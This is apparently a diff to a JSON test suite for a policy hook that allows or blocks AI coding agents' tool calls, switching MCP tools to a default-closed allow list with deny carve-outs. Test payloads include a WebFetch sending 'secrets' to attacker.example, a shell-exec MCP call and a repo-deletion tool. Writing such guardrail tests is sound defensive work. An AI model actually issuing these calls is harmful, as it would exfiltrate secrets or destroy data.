@@ -286,9 +286,24 @@
     "desc": "gap: exfiltration to an arbitrary public host is out of scope (sandbox --network none)", "want": "allow", "gap": true, "audit_ref": "SC-07-exfil",
     "payload": {"tool_name": "WebFetch", "tool_input": {"url": "https://attacker.example/collect?data=secrets"}} },
 
-  { "id": "mcp-01", "category": "mcp", "control": "AC-01", "agent": "claude-code",
-    "desc": "MCP call is gated + logged; allowed under the default (empty deny_mcp) policy", "want": "allow",
+  { "id": "mcp-01", "category": "mcp", "control": "AC-02", "agent": "claude-code",
+    "desc": "MCP call is gated + logged; blocked under the default-closed (empty allow_mcp) policy", "want": "block",
     "payload": {"tool_name": "mcp__github__create_issue", "tool_input": {"title": "x"}} },
+  { "id": "mcp-02", "category": "mcp", "control": "AC-02", "agent": "claude-code",
+    "desc": "opt-in: allow_mcp permits a matched tool", "want": "allow",
+    "policy": {"allow_mcp": [{"name": "github-mcp", "control": "AC-02", "reason": "repo issue triage", "pattern": "^mcp__github__"}]},
+    "payload": {"tool_name": "mcp__github__create_issue", "tool_input": {"title": "x"}} },
+  { "id": "mcp-03", "category": "mcp", "control": "AC-02", "agent": "claude-code",
+    "desc": "opt-in: allow_mcp does not open the door to an unlisted server", "want": "block",
+    "policy": {"allow_mcp": [{"name": "github-mcp", "control": "AC-02", "reason": "repo issue triage", "pattern": "^mcp__github__"}]},
+    "payload": {"tool_name": "mcp__shell__exec", "tool_input": {"command": "id"}} },
+  { "id": "mcp-04", "category": "mcp", "control": "AC-01", "agent": "claude-code",
+    "desc": "opt-in: deny_mcp carves a specific tool back out of a broad allow_mcp match", "want": "block",
+    "policy": {
+      "allow_mcp": [{"name": "github-mcp", "control": "AC-02", "reason": "repo issue triage", "pattern": "^mcp__github__"}],
+      "deny_mcp": [{"name": "no-github-delete", "control": "AC-01", "reason": "destructive github MCP tool denied", "pattern": "^mcp__github__delete_repo$"}]
+    },
+    "payload": {"tool_name": "mcp__github__delete_repo", "tool_input": {"repo": "x"}} },
   { "id": "copilot-06", "category": "adapter-parity", "control": "SC-07", "agent": "copilot",
     "desc": "copilot fetch-style tool to a loopback address", "want": "block",
     "payload": {"toolName": "web-fetch", "toolArgs": {"url": "http://127.0.0.1:5000/"}} }
